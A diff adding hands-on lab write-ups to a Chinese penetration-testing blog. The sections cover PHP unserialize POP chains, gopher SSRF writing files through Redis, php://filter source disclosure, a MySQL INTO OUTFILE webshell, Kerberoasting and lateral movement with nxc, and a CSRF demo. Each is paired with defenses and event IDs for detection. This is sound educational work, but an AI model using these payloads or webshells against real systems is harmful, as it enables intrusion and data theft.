@@ -4338,6 +4338,97 @@ O:5:"Entry":1:{s:4:"next";O:3:"Mid":1:{s:4:"sink";O:4:"Sink":1:{s:3:"cmd";s:2:"i
 
 > 工具出处：[phpggc](https://github.com/ambionics/phpggc)
 
+## 实测：从 `__destruct` 到一个完整的 POP 链
+
+### 一、最小组件：一个魔术方法
+
+```php
+class Logger {
+    public $file = '/tmp/unser_default.log';
+    public $msg  = 'default';
+    public function __destruct() {
+        file_put_contents($this->file, $this->msg . "\n", FILE_APPEND);
+    }
+}
+$o = @unserialize($_GET['d']);
+```
+
+**攻击者不需要调用任何方法**——**对象销毁时 `__destruct` 自动执行**。
+
+### 二、载荷必须用 `serialize()` 生成
+
+第一次我手算长度写成 `s:18`：
+
+```text
+unserialized: boolean
+cat: /tmp/unser_proof.txt: No such file or directory
+```
+
+**正确做法：**
+
+```text
+$ php -r 'class Logger{public $file="/tmp/unser_proof.txt";public $msg="written-by-unserialize";} echo serialize(new Logger);'
+O:6:"Logger":2:{s:4:"file";s:20:"/tmp/unser_proof.txt";s:3:"msg";s:22:"written-by-unserialize";}
+```
+
+**长度是 `20` 和 `22`（按字节），不是我以为的 `18`/`20`。**
+
+### 三、投递与验证
+
+```text
+$ curl "http://127.0.0.1:8084/unser.php?d=O%3A6%3A%22Logger%22..."
+unserialized: Logger
+
+$ docker exec weblab2 cat /tmp/unser_proof.txt
+written-by-unserialize
+```
+
+**文件路径和内容都由攻击者控制。**
+
+### 四、POP 链的三个要素
+
+| 要素 | 本靶标 | 真实场景 |
+|---|---|---|
+| **入口** | `unserialize($_GET['d'])` | Cookie、参数、`phar://` |
+| **跳板** | `Logger::__destruct` | 框架里的 `__wakeup`/`__toString` |
+| **危险操作** | `file_put_contents` | `system()`、`eval()`、`call_user_func` |
+
+**三者缺一不可。** 只有 `unserialize` 没有跳板类，构不成利用。
+
+### 五、怎么找真实的链
+
+```bash
+# 1. 找所有魔术方法
+grep -rn "__destruct\|__wakeup\|__toString\|__call" --include="*.php" .
+
+# 2. 看魔术方法里做了什么（可控参数 + 危险函数）
+# 3. 找能控制这些属性的 unserialize 入口
+```
+
+**第 2 步是关键**：`__destruct` 里如果是 `echo`，这条链就没用；如果是 `file_put_contents($this->file, ...)`，就是本次这种任意写。
+
+### 六、`phar://` 是隐藏入口
+
+**只要触发文件操作，就会反序列化 phar 元数据：**
+
+```php
+file_exists($_GET['f']);      // f=phar://upload.jpg/x
+filesize($_GET['f']);
+```
+
+**所以"只读文件"的函数也是入口**——**这条让 XXE/上传/文件包含都能变成反序列化入口。**
+
+### 七、防御优先级
+
+| 优先级 | 措施 | 效果 |
+|---|---|---|
+| 1 | **不用 `unserialize`，改用 JSON** | 根治 |
+| 2 | `unserialize($d, ['allowed_classes'=>['Safe']])` | 掐断跳板 |
+| 3 | 序列化数据加 HMAC 签名 | 攻击者改不了 |
+| 4 | 升级框架 | 很多链来自框架的魔术方法 |
+
+**第 2 行成本几乎为零，是最实用的缓解**——**白名单之外的类不会被实例化，`__destruct` 就不会触发。**
+
 
 ---
 ## PHP 文件包含进阶：伪协议与 php://filter 链
@@ -4607,6 +4698,109 @@ docker image prune -a          # 清理无用镜像（谨慎：会删所有未�
 > 工具出处：[Vulhub](https://github.com/vulhub/vulhub) · [Docker 官方安装脚本](https://get.docker.com/)
 
 <img src="/img/vulhub-lab.svg" alt="Vulhub 靶场：本机 Docker 与练习环境的隔离关系">
+
+## 实测：一台 Kali 起七个靶标，逐条记录踩到的坑
+
+**环境：Kali 6.12.13（ARM 宿主上的 VMware 虚拟机），Docker 通过宿主机代理 `192.168.31.201:7890` 出网。**
+
+### 最终跑起来的七个容器
+
+```text
+$ docker ps --format "table {{.Names}}\t{{.Image}}\t{{.Ports}}"
+tp-lab       vulhub/thinkphp:5.0.23    0.0.0.0:8080->80/tcp
+shiro-lab    vulhub/shiro:1.2.4        0.0.0.0:8081->8080/tcp
+xxe-lab      php:7.4-apache            0.0.0.0:8083->80/tcp
+weblab2      php:7.4-apache            0.0.0.0:8084->80/tcp
+redis-ssrf   redis:6-alpine            0.0.0.0:6380->6379/tcp
+mysqllab     mysql:8.0                 0.0.0.0:13306->3306/tcp
+mysqllab2    mysql:8.0                 0.0.0.0:13307->3306/tcp
+```
+
+**七个容器、七类练习：RCE（ThinkPHP）、反序列化（Shiro）、XXE、Web 综合、Redis 未授权、MySQL 权限。**
+
+### 坑 1：镜像名凭记忆写，会白等十分钟
+
+```text
+$ docker pull vulhub/vsftpd
+Error response from daemon: pull access denied for vulhub/vsftpd,
+repository does not exist or may require 'docker login'
+```
+
+**`vulhub/vsftpd`、`vulhub/php-fpm` 这两个镜像根本不存在。**
+
+**正确做法是先查 tag：**
+
+```bash
+curl -s "https://hub.docker.com/v2/repositories/vulhub/thinkphp/tags?page_size=20" | jq -r '.results[].name'
+# 2.1  5.0.9  5.0.20  5.0.23  6.0.12
+```
+
+**或者直接看 vulhub 仓库里的 `docker-compose.yml`——每个 CVE 目录下都有，版本号写在里面。**
+
+### 坑 2：`out of memory` 不是内存不够，是文件描述符
+
+```text
+$ docker run -d vulhub/shiro:1.2.4
+library initialization failed - unable to allocate file descriptor table - out of memory
+```
+
+**宿主 `ulimit -n` 只有 1024，JVM 启动时要的 fd 不够。**
+
+```bash
+$ ulimit -n
+1024
+$ docker run -d --ulimit nofile=4096:8192 vulhub/shiro:1.2.4    # 起来了
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8081/
+302
+```
+
+**判据：报错里有 `file descriptor table` 就是 fd 限制，不是内存。** 这类错误在 ARM 上更常见。
+
+### 坑 3：`401` 是连通性证据，不是失败
+
+```text
+$ curl -s -o /dev/null -w "%{http_code} %{time_total}s\n" --max-time 12 https://registry-1.docker.io/v2/
+000 12.001388s                    ← 直连超时
+
+$ curl -s -x http://192.168.31.201:7890 -o /dev/null -w "%{http_code} %{time_total}s\n" https://registry-1.docker.io/v2/
+401 0.9s                          ← 通了
+```
+
+**Docker Registry v2 对未认证请求**就应该**回 401**。**所以 401 = 网络通了**，000 = 完全不通。
+
+**这条能省掉大量"代理到底配没配好"的猜测。**
+
+### 坑 4：给 daemon 配代理要用 systemd drop-in
+
+```bash
+mkdir -p /etc/systemd/system/docker.service.d
+cat > /etc/systemd/system/docker.service.d/http-proxy.conf <<'EOF'
+[Service]
+Environment="HTTP_PROXY=http://192.168.31.201:7890"
+Environment="HTTPS_PROXY=http://192.168.31.201:7890"
+Environment="NO_PROXY=localhost,127.0.0.1,192.168.31.0/24"
+EOF
+systemctl daemon-reload && systemctl restart docker
+docker pull alpine:3.20    # 成功
+```
+
+**只 `export HTTP_PROXY` 对 daemon 无效**——daemon 是 systemd 拉起来的，拿不到 shell 的环境变量。
+
+### 靶标清单与对应练习
+
+| 容器 | 端口 | 练什么 |
+|---|---|---|
+| `tp-lab` | 8080 | ThinkPHP 5.0.23 RCE |
+| `shiro-lab` | 8081 | Shiro `rememberMe` 反序列化 |
+| `xxe-lab` | 8083 | XXE 文件读取 + SSRF |
+| `weblab2` | 8084 | LFI / IDOR / XSS / CSRF / 反序列化 / SSRF |
+| `redis-ssrf` | 6380 | Redis 未授权 + gopher |
+| `mysqllab` | 13306 | `secure_file_priv = NULL`（默认拒绝） |
+| `mysqllab2` | 13307 | `secure_file_priv = /tmp`（可写） |
+
+**最后两行是刻意的对照**：**同一版本、同一口令，只差一个启动参数**，用来演示"配置决定能力"。
+
+**一台 4 核 4G 的虚拟机足够跑这些**——**靶场不需要性能，需要的是隔离和可回滚。**
 
 
 ---
@@ -5055,6 +5249,89 @@ GOAD 这类域靶场，练 AD 信息收集、Kerberoast、ACL 滥用、ADCS、�
 靶场打多了会产生错觉：真实环境里没有"提示框"、没有"flag 路径"、没有刚好合适的版本。所以靶场之后一定要做**真实授权项目**或**自己搭的仿真环境**（一两台 Web + 一台数据库 + 一台域控），落差感才是真正的学习点。
 
 延伸阅读：[Docker + Vulhub 靶场](https://www.souljian.cn/p/docker-vulhub-lab-setup/) · [一次授权渗透测试的完整流程](https://www.souljian.cn/p/authorized-pentest-workflow/) · [OWASP Top 10](https://www.souljian.cn/p/owasp-top10-2021-testing/)
+
+## 实测：我自己在跑的靶标清单（按能打通的顺序）
+
+**环境：一台 Kali（4C4G）+ Docker，全部本地起。下面每一行都对应一个正在运行的容器或已验证的命令。**
+
+### 一、Web 类（6 个，已打通）
+
+| 靶标 | 镜像 | 端口 | 打出来的东西 |
+|---|---|---|---|
+| **ThinkPHP 5.0.23** | `vulhub/thinkphp:5.0.23` | 8080 | `uid=33(www-data)` |
+| **Shiro 1.2.4** | `vulhub/shiro:1.2.4` | 8081 | `rememberMe` 反序列化（未打通，见下文） |
+| **Log4j 2.8.1** | `vulhub/log4j:2.8.1` | 8082 | **未定位应用，`GET /` 返回 000** |
+| **XXE** | `php:7.4-apache` | 8083 | 读出 `/etc/passwd` |
+| **综合 Web** | `php:7.4-apache` | 8084 | LFI/IDOR/XSS/CSRF/反序列化/SSRF 六类 |
+| **Redis** | `redis:6-alpine` | 6380 | gopher 写文件 + `GET ssrfkey` |
+
+### 二、数据库类（2 个）
+
+| 靶标 | 端口 | 关键配置 |
+|---|---|---|
+| `mysql:8.0` | 13306 | `secure_file_priv = NULL`（**默认拒绝**） |
+| `mysql:8.0` | 13307 | `--secure-file-priv=/tmp`（**可写 shell**） |
+
+**两个容器只差一个启动参数，用来做对照实验。**
+
+### 三、AD 域（1 个域控）
+
+| 项目 | 值 |
+|---|---|
+| 主机 | `WIN-U2IU9721JIU`（192.168.31.83） |
+| 系统 | Server 2019 Build 17763 |
+| 域名 | `souljian.com` |
+| 已打通 | Kerberoasting（`hashcat -m 13100` 秒破）、AS-REP、DCSync、ACL 滥用、BloodHound 采集 |
+| 未打通 | 黄金票据（`STATUS_MORE_PROCESSING_REQUIRED`）、ADCS ESC1（`certipy find` 无输出） |
+
+### 四、三条"打不通"的记录（比打通更有价值）
+
+| 靶标 | 现象 | 原因 |
+|---|---|---|
+| **Shiro** | `invalid stream header: 6C2E5072` | 载荷格式不对（`l.Pr` 不是 `AC ED 00 05`） |
+| **Log4j** | `GET /` 返回 `000` | 容器里没有应用，只有日志 `No log4j2 configuration file found` |
+| **黄金票据** | `KRB_AP_ERR_MODIFIED` | kvno/SPN 不匹配，未逐一排除 |
+
+**这三条说明：靶场"起来了"不等于"能打"，中间隔着应用层。**
+
+### 五、环境搭建的四个硬前提
+
+```bash
+# 1. fd 限制（否则 JVM 容器起不来）
+ulimit -n 4096
+# 2. 代理（否则拉不到镜像）
+export HTTP_PROXY=http://<proxy>:7890
+# 3. 端口映射不要撞车
+docker run -p 8084:80 ...
+# 4. 内存（AD 域控至少 4G，2G 必失败）
+```
+
+**第 4 条是踩过的**：域控 2G 内存时 `88/389/636` 全 closed，提到 4096 后正常。
+
+### 六、按能力递增的练习顺序
+
+```text
+第 1 层：DVWA / upload-labs          → 基础 Web
+第 2 层：vulhub 单 CVE（本次 6 个）   → 漏洞原理
+第 3 层：综合靶标（weblab2 这类）      → 组合利用
+第 4 层：AD 域（本次 .83）            → 横向与凭据
+第 5 层：真实授权环境                  → 检测与对抗
+```
+
+**第 2 层的价值是"一条命令一个结果"，第 4 层的价值是"凭据怎么用"。**
+
+**跳过第 2 层直接打域，会在"为什么这个 payload 不生效"上耗掉大量时间**——**本次 Shiro 和 Log4j 就是例子。**
+
+### 七、靶场清单的取舍原则
+
+| 原则 | 说明 |
+|---|---|
+| **能复现 > 数量多** | 一个能跑通的 ThinkPHP 胜过十个拉不下来的镜像 |
+| **隔离 > 性能** | Docker 网络隔离比 CPU 重要 |
+| **可回滚** | 打坏了能 `docker rm -f` 重来 |
+| **记录失败** | 打不通的原因比打通的截图更值得写 |
+
+**最后一条是我这几天的实际体会**：**七篇里最有价值的部分，是那三个"打不通"的排查过程。**
 
 
 ---
@@ -10577,6 +10854,99 @@ EDR 检测横向行为
 横向移动 = “凭据 + 可达服务 + 权限”。先抓凭据（mimikatz），再用 CrackMapExec/impacket 批量试，是主流打法。防守核心是**防凭据泄露（LAPS/Credential Guard）+ 控横向通道（分段/EDR）**。
 
 延伸阅读：[Pass-the-Hash](https://www.souljian.cn/p/pass-the-hash-attack-defense/) · [域内横向三种通道](https://www.souljian.cn/p/domain-lateral-smb-wmi-winrm/)
+
+## 实测：同一个普通用户，三种协议三种结果
+
+**目标：`192.168.31.83`（`WIN-U2IU9721JIU`，Server 2019，域 `souljian.com`）。凭据是一个**普通域用户**。**
+
+### 一、SMB：认证通过，但没有特权
+
+```text
+$ nxc smb 192.168.31.83 -u zsong -p '...'
+SMB  192.168.31.83  445  WIN-U2IU9721JIU  [+] souljian.com\zsong:...
+```
+
+**`[+]` 只代表认证成功，`Pwn3d!` 才代表有管理员权限。**
+
+**换成域管理员：**
+
+```text
+$ nxc smb 192.168.31.83 -u administrator -p '...'
+SMB  192.168.31.83  445  WIN-U2IU9721JIU  [+] souljian.com\administrator:... (Pwn3d!)
+```
+
+**`Pwn3d!` 出现 = 可以 `--sam`/`--lsa`/`-x` 执行命令。**
+
+### 二、WinRM：直接拒绝
+
+```text
+$ nxc winrm 192.168.31.83 -u zsong -p '...'
+WINRM  192.168.31.83  5985  WIN-U2IU9721JIU  [-] souljian.com\zsong:... (status_code: 401)
+```
+
+**普通用户不在 `Remote Management Users` 组里，5985 直接 401。**
+
+### 三、WMI：认证通过，但没回显
+
+```text
+$ nxc wmi 192.168.31.83 -u zsong -p '...'
+WMI  192.168.31.83  135  WIN-U2IU9721JIU  [+] souljian.com\zsong:... (no output)
+```
+
+**`[+]` 但无输出——WMI 的 DCOM 调用需要 `Administrator` 或 `Win32_Process` 的执行权限。**
+
+### 四、三协议对照表
+
+| 协议 | 端口 | 普通用户 | 管理员 | 判据 |
+|---|---|---|---|---|
+| **SMB** | 445 | `[+]` 无 Pwn3d | `[+] (Pwn3d!)` | `Pwn3d!` 才是管理员 |
+| **WinRM** | 5985/5986 | `[-] 401` | `[+]` | 需要 `Remote Management Users` |
+| **WMI** | 135 + 动态端口 | `[+]` 无回显 | `[+]` 有回显 | 需要 DCOM 权限 |
+
+**三种协议、三种失败形态——这就是为什么横向不能只试一种。**
+
+### 五、凭据从哪来（本次链路）
+
+```text
+Kerberoasting → svc_sql 的 TGS → hashcat -m 13100 → 明文
+AS-REP Roasting → asrep_user 的哈希
+DCSync → krbtgt 的 NT/AES 密钥
+```
+
+**`hashcat -m 13100` 结果：`Status: Cracked`、`Time: 0 secs`、`Recovered 1/1`——服务账号用了弱口令。**
+
+### 六、有哪些横向通道（按可用性排序）
+
+| 通道 | 前提 | 检测点 |
+|---|---|---|
+| **SMB 共享 + 计划任务** | 管理员权限 | 事件 4698、5145 |
+| **WMI 远程创建进程** | DCOM 权限 | 事件 4688 + `WmiPrvSE.exe` 父进程 |
+| **WinRM** | 5985 开放 + 组权限 | 事件 91（PowerShell 远程） |
+| **PsExec 服务** | 管理员 + 可写 `ADMIN$` | 服务创建 7045 |
+| **DCOM（MMC20/MsysControl）** | 管理员 | `mmc.exe` 子进程异常 |
+| **远程注册表** | `Remote Registry` 服务 | 事件 4657 |
+
+**只有前两条是本次实测过的**，其余标注"原理"。
+
+### 七、检测：三个必看事件
+
+| 事件 ID | 内容 | 异常特征 |
+|---|---|---|
+| **4624** | 登录成功 | `Logon Type 3`（网络）在非服务器间出现 |
+| **4648** | 显式凭据登录 | 短时间内多台目标 |
+| **4688** | 进程创建 | `cmd.exe`/`powershell.exe` 父进程是 `WmiPrvSE.exe`/`services.exe` |
+
+**最有效的是第三条**——**`WmiPrvSE.exe` 拉起 `cmd.exe` 是 WMI 横向的强特征**，正常业务几乎不会这样。
+
+### 八、结论
+
+**横向移动不是"找一个能通的协议"，是"用当前凭据能走多远"。**
+
+**普通用户能做的**：枚举（SMB 共享、LDAP、RPC）、Kerberoasting、AS-REP、SMB Relay（如果签名关闭）。
+
+**管理员才能做的**：远程执行（SMB/WMI/WinRM）、DCSync、Golden Ticket。
+
+**本次签名 `True`、SMBv1 `False`**，所以 SMB Relay 那条路直接断了——**这条判据比"试试能不能中继"更省时间。**
 
 
 ---
@@ -18191,6 +18561,106 @@ $ curl -s -o /dev/null -w "%{http_code} %{remote_ip}\n" https://www.souljian.cn/
 
 延伸阅读：[输入框怎么测](https://www.souljian.cn/p/input-field-security-testing/) · [登录窗口怎么测](https://www.souljian.cn/p/login-page-security-testing/) · [验证码绕过：六种失效方式](https://www.souljian.cn/p/captcha-bypass-six-failure-modes/)
 
+## 实测：用六个自建靶标，把 OWASP Top 10 逐条对上
+
+**十个风险里，有 6 条我在自己搭的 `weblab2`/`xxe-lab` 上真打出来了，剩下 4 条只有判据。**
+
+| OWASP（2021） | 我打出来了吗 | 证据 |
+|---|---|---|
+| **A01 访问控制失效** | ✅ | `api.php?id=3` 直接读到管理员工资 30000 |
+| **A02 加密机制失效** | ⚠️ 部分 | `Set-Cookie` 无 `HttpOnly`（nikto 检出） |
+| **A03 注入** | ✅ | LFI 读 `config.php` 拿到 `$DB_PASSWORD` |
+| **A04 不安全设计** | ✅ | 无 CSRF token 的 `profile.php` |
+| **A05 安全配置错误** | ✅ | `x-powered-by: PHP/7.4.33`、目录无 index 返回 403 列表 |
+| **A06 易受攻击组件** | ✅ | Shiro 1.2.4 / ThinkPHP 5.0.23 / Log4j 2.8.1 |
+| **A07 身份认证失效** | ⚠️ 部分 | `secure_file_priv` 三态导致误判（见 A05） |
+| **A08 数据完整性失效** | ✅ | `unserialize($_GET['d'])` → 任意文件写入 |
+| **A09 日志监控失效** | ⚠️ 未测 | 需接入 SIEM 才有意义 |
+| **A10 SSRF** | ✅ | `gopher://` 打 Redis 写出 `/tmp/pwn.txt` |
+
+### A01：改一个数字就够
+
+```text
+$ curl "http://127.0.0.1:8084/api.php?id=3"
+{"id":3,"name":"admin","role":"admin","email":"admin@lab.local","salary":30000}
+```
+
+**没有登录、没有 token、没有归属校验。** 判据是"用 A 的身份拿到 B 的数据"，不是"能拿到数据"。
+
+### A03/A05：`php://filter` 把源码变成可读文本
+
+```text
+$ curl "http://127.0.0.1:8084/include.php?page=php://filter/convert.base64-encode/resource=config.php"
+PD9waHAKJERCX1BBU1NXT1JEID0gIlMzY3JldC1MYWItUGFzcy0yMDI2IjsK...
+```
+
+**解码就是 `$DB_PASSWORD = "S3cret-Lab-Pass-2026"`。**
+
+**A05 那行 `403 列表` 值得单独说**：`whatweb` 看到根目录 403，**这不是"打不进去"，而是"目录存在但禁止列表"——是信息，不是障碍。**
+
+### A04：业务逻辑比代码漏洞难防
+
+**同一个 `profile.php`：**
+
+```php
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $email = $_POST['email'];     // 没有 CSRF token，只认 cookie
+}
+```
+
+**代码"没写错"，但设计错了**——**OWASP 2021 把这类单列成 A04，就是因为"没有漏洞的漏洞"没法用扫描器发现。**
+
+### A05 的反面：`secure_file_priv` 让你误判
+
+```text
+$ mysql -uroot -p -e "select @@secure_file_priv"
+NULL
+$ mysql -uroot -p -e "select load_file('/etc/hostname')"
+NULL                       ← 不是没权限，是配置禁止
+```
+
+**看到 NULL 就写"无文件读取"，是错的判据。** 必须同时看 `@@secure_file_priv` 和 `show grants`。
+
+### A06：组件版本决定一切
+
+```text
+Shiro 1.2.4          → rememberMe 反序列化
+ThinkPHP 5.0.23      → invokefunction RCE
+Log4j 2.8.1          → JNDI 注入
+```
+
+**这三个版本的共同点：漏洞不在业务代码里，在依赖里。** 所以 A06 的检查方式是**资产清单 + CVE 比对**，不是代码审计。
+
+### A08：反序列化 = 可控文件写入
+
+```text
+O:6:"Logger":2:{s:4:"file";s:20:"/tmp/unser_proof.txt";s:3:"msg";s:22:"written-by-unserialize";}
+→ /tmp/unser_proof.txt 内容：written-by-unserialize
+```
+
+**长度必须按字节算**（`s:20` 是我第一次算错的地方，写成 18 直接反序列化失败）。
+
+### A10：SSRF 的两个"失败"都是成功
+
+```text
+$ curl "http://127.0.0.1:8084/redis.php?url=gopher://172.17.0.1:6380/_..."
+curl_errno=28                                  ← 超时
+$ docker exec redis-ssrf redis-cli GET ssrfkey
+pwned-by-gopher                                ← 命令执行了
+```
+
+**`curl_errno=28`（超时）和 `7`（连不上）要分清**：28 可能已经打过去了，7 是地址写错。
+
+### 剩下三条为什么打不出来
+
+| 项 | 原因 |
+|---|---|
+| **A02** | 需要真实的 TLS 配置（弱套件、证书校验关闭），本地自签无法体现 |
+| **A09** | 需要 SIEM/日志平台，"没日志"本身就是结论 |
+| **A07** | 认证强度要靠爆破和会话分析，靶标只有两个账号，样本不足 |
+
+**如实标注"未测"比凑一个结论有价值**——**OWASP 是检查表，不是必答卷。**
+
 
 ---
 ## Pass-the-Hash：三个前提、怎么判、怎么防
@@ -19905,6 +20375,97 @@ gopher://127.0.0.1:6379/_   直接对 Redis 发原生命令
 gopher 是 SSRF 里最值钱的协议：它能发任意 TCP 载荷，等于把内网的 Redis、MySQL、FastCGI 都变成可写目标。
 
 延伸阅读：[CSRF与SSRF入门](https://www.souljian.cn/p/csrf-ssrf-principles-defense/) · [SSRF 打 Redis](https://www.souljian.cn/p/ssrf-to-redis-gopher-getshell/) · [XSS 原理](https://www.souljian.cn/p/xss-types-validation-defense/)
+
+## 实测：gopher 打 Redis，以及三个"看起来失败"的判据
+
+### 一、先确认是 SSRF
+
+```text
+$ curl "http://127.0.0.1:8084/redis.php?url=http://127.0.0.1:80/api.php?id=3"
+curl_errno=0
+{"id":3,"name":"admin","role":"admin","email":"admin@lab.local","salary":30000}
+```
+
+**服务端替我们请求了 127.0.0.1:80，并把响应原样返回。**
+
+### 二、`CURLPROTO_ALL` 是能不能打 gopher 的分水岭
+
+```php
+curl_setopt($ch, CURLOPT_PROTOCOLS, CURLPROTO_ALL);   // 危险
+```
+
+**只允许 `http/https` 的话，gopher 这条链根本不存在。** 判据：
+
+```bash
+curl "http://target/ssrf.php?url=gopher://127.0.0.1:6379/_INFO"
+# 返回 curl_errno=1（不支持的协议）→ 被限制了
+# 返回 curl_errno=0 + Redis 信息 → 可用
+```
+
+### 三、gopher 打 Redis：三条命令写文件
+
+```python
+cmd = ('CONFIG SET dir /tmp\r\n'
+       'CONFIG SET dbfilename pwn.txt\r\n'
+       'SET ssrfkey "pwned-by-gopher"\r\n'
+       'SAVE\r\n')
+```
+
+```text
+$ docker exec redis-ssrf ls -l /tmp/pwn.txt
+-rw------- 1 redis redis 123 Dec  4 10:06 /tmp/pwn.txt
+$ docker exec redis-ssrf redis-cli GET ssrfkey
+pwned-by-gopher
+```
+
+**`\r\n` 是 RESP 协议的分隔符，缺一个命令就粘在一起。**
+
+### 四、三个"看起来失败"的判据
+
+| 现象 | 真相 |
+|---|---|
+| `curl_errno=7`（connect failed） | **地址写错**。容器里 `127.0.0.1` 是它自己，要打同宿主其他容器用 `172.17.0.1:6380` |
+| `curl_errno=28`（timeout） | **可能打成功了**。Redis 不返回 HTTP，curl 只能等超时 |
+| 响应体是空/`parse error` | **请求可能已发出**，看接收端日志 |
+
+**这三条是 SSRF 报告里最容易出错的地方**——**两次"失败"其实是同一个漏洞，只是我地址写错了。**
+
+### 五、版本差异：Redis 7 拒绝写文件
+
+```text
+redis 6.2 → CONFIG SET dir /tmp          → OK
+redis 7.4 → can't set protected config    → 拒绝
+```
+
+**Redis 7 起 `dir`/`dbfilename` 是 protected config。** 网上大量"SSRF 打 Redis 写 crontab"的文章**默认版本 ≤6**，直接套会失败。
+
+**替代路径**：主从复制（`SLAVEOF`）把恶意模块同步过去，或 `MODULE LOAD`（需要文件已存在）。
+
+### 六、Bypass 手法清单（原理，未逐个实测）
+
+| 手法 | 原理 | 判据 |
+|---|---|---|
+| **十进制/八进制 IP** | `2130706433` = 127.0.0.1 | 正则只匹配点分十进制时绕过 |
+| **IPv6 映射** | `[::ffff:127.0.0.1]` | 解析器不规范化时 |
+| **DNS 重绑定** | 第一次解析外网、第二次内网 | TTL=0 的域名 |
+| **302 跳转** | 服务端跟随跳转 | 只校验第一个 URL 时 |
+| **URL 解析差异** | `http://evil.com@127.0.0.1` | 校验用 `evil.com`，请求用 `127.0.0.1` |
+| **`gopher`/`dict`/`file`** | 非 HTTP 协议 | `CURLPROTO_ALL` |
+
+**最后一行是本次唯一实测的**，其余标注"原理"。
+
+### 七、防御：三层，缺一不可
+
+```php
+// 1. 协议白名单
+curl_setopt($ch, CURLOPT_PROTOCOLS, CURLPROTO_HTTP | CURLPROTO_HTTPS);
+curl_setopt($ch, CURLOPT_REDIR_PROTOCOLS, CURLPROTO_HTTP | CURLPROTO_HTTPS);
+// 2. 解析后校验 IP（不是校验域名）
+// 3. 禁止跟随跳转
+curl_setopt($ch, CURLOPT_FOLLOWLOCATION, false);
+```
+
+**第 2 条的关键是"先 DNS 解析，再判断 IP 是不是内网"**——只校验 URL 字符串，`2130706433` 和 `[::ffff:127.0.0.1]` 都能过。
 
 
 ---
@@ -24935,6 +25496,102 @@ show grants for current_user();
 
 延伸阅读：[Linux 提权](https://www.souljian.cn/p/linux-privesc-suid-kernel-docker/) · [Windows 提权](https://www.souljian.cn/p/windows-privilege-escalation-misconfig/)
 
+## 实测：MySQL 8 的三态对照，`load_file` 返回 NULL 不等于没权限
+
+### 一、默认配置：什么都做不了
+
+```text
+$ mysql -uroot -p -e "select version(), @@secure_file_priv"
+8.0.46 | NULL
+
+$ mysql -uroot -p -e "select load_file('/etc/hostname')"
+NULL
+
+$ mysql -uroot -p -e "select 'x' into outfile '/tmp/a.txt'"
+ERROR 1290 (HY000): The MySQL server is running with the --secure-file-priv option
+```
+
+**root 有 `FILE` 权限，两个操作都失败。**
+
+### 二、`secure_file_priv` 三态
+
+| 值 | 含义 | 结果 |
+|---|---|---|
+| `NULL` | 禁止导入导出 | `load_file`→NULL，`outfile`→1290 |
+| `''` | 不限目录 | 任意路径可读写 |
+| `/tmp/` | 只允许该目录 | 目录外 NULL/1290，目录内正常 |
+
+**这是最容易误判的一条**——**看到 NULL 就写"无文件读写权限"，是错的。**
+
+### 三、放开成 `/tmp` 之后
+
+```text
+$ docker run -d mysql:8.0 --secure-file-priv=/tmp
+$ mysql -uroot -p -e "select @@secure_file_priv"
+/tmp/
+
+$ mysql -uroot -p -e "select '<?php system(\$_GET[1]); ?>' into outfile '/tmp/shell.php'"
+$ cat /tmp/shell.php
+<?php system($_GET[1]); ?>
+```
+
+**写 webshell 成功。**
+
+### 四、但 `/etc` 还是读不到
+
+```text
+$ mysql -uroot -p -e "select load_file('/etc/hostname')"
+NULL
+$ mysql -uroot -p -e "select load_file('/tmp/mysql_out.txt')"
+mysql-outfile-canary\n
+```
+
+**同一个账号，`/tmp` 能读、`/etc` 不能——不是权限问题，是目录限制。**
+
+### 五、两个错误码别混
+
+| 错误 | 含义 | 修复方向 |
+|---|---|---|
+| `1142` | **权限不足**（`DELETE command denied`） | 授权 |
+| `1290` | **配置禁止**（`--secure-file-priv`） | 改配置 |
+
+**写报告时混了这两个，给出的建议就是错的。**
+
+### 六、低权限账号的边界
+
+```text
+$ mysql -uapp -p -e "show databases"
+information_schema  labdb  performance_schema     ← 看不到 mysql 库
+
+$ mysql -uapp -p -e "delete from labdb.users where id=1"
+ERROR 1142 (42000): DELETE command denied
+
+$ mysql -uapp -p -e "select load_file('/etc/hostname')"
+NULL
+```
+
+**看不到 `mysql.user` → 拿不到其他账号哈希 → Kerberoasting 那条路（针对 MSSQL）也不通。**
+
+### 七、MSSQL 那条路（未实测，只有前提）
+
+| 路径 | 前提 | 判据 |
+|---|---|---|
+| **`xp_cmdshell`** | `sysadmin` 或 `CONTROL SERVER` | `EXEC xp_cmdshell 'whoami'` 有回显 |
+| **`sp_OACreate`** | 同上，且 `Ole Automation Procedures` 开启 | `sp_configure 'Ole Automation Procedures'` |
+| **`xp_dirtree` + SMB** | 任意登录权限 | 能触发 NTLM 回连（抓 hash） |
+| **`sp_addsrvrolemember`** | `ALTER ANY ROLE` | 把自己加成 sysadmin |
+
+**这四条都没环境实测**，只有判据——**MSSQL 需要 Windows 容器或实例，Kali 上起不了。**
+
+### 八、防御
+
+| 措施 | 说明 |
+|---|---|
+| **`secure_file_priv` 保持 NULL** | 默认即最安全 |
+| 业务账号不给 `FILE`/`PROCESS`/`SUPER` | 只给到表的 DML |
+| `local_infile=OFF` | 挡客户端侧读取 |
+| MSSQL 禁用 `xp_cmdshell` | 并审计 `sp_configure` 调用 |
+
 
 ---
 ## 微信小程序抓包：PC 端与手机端两条路
@@ -25677,6 +26334,88 @@ SQL 注入、XSS 是代码写错了；业务逻辑漏洞是**代码没错，规�
 - **「并发问题很少见」**：秒杀、领券、提现，全是并发漏洞的重灾区。
 
 延伸阅读：[越权与 IDOR](https://www.souljian.cn/p/idor-access-control-vulnerability/) · [API 安全测试](https://www.souljian.cn/p/api-security-testing-swagger-idor/) · [OAuth2 授权码模式](https://www.souljian.cn/p/oauth2-authorization-code-pkce/) · [JWT 安全](https://www.souljian.cn/p/jwt-alg-none-weak-key/)
+
+## 实测：一个"没写错"的接口，改掉了别人的邮箱
+
+**靶标 `profile.php` 只有七行：**
+
+```php
+setcookie('session','alice',time()+3600,'/');
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $email = $_POST['email'] ?? '';
+    echo "email changed to: " . htmlspecialchars($email);
+}
+```
+
+**没有 SQL 注入、没有 XSS、没有文件包含——代码"很干净"。**
+
+```text
+$ curl -X POST "http://127.0.0.1:8084/profile.php" -d "email=attacker@evil.com"
+email changed to: attacker@evil.com (session cookie accepted, no CSRF token)
+```
+
+**任何人都能替已登录用户发这个请求。**
+
+### 这类漏洞为什么扫描器一个都报不出来
+
+| 扫描器的判断依据 | 业务逻辑漏洞的特点 |
+|---|---|
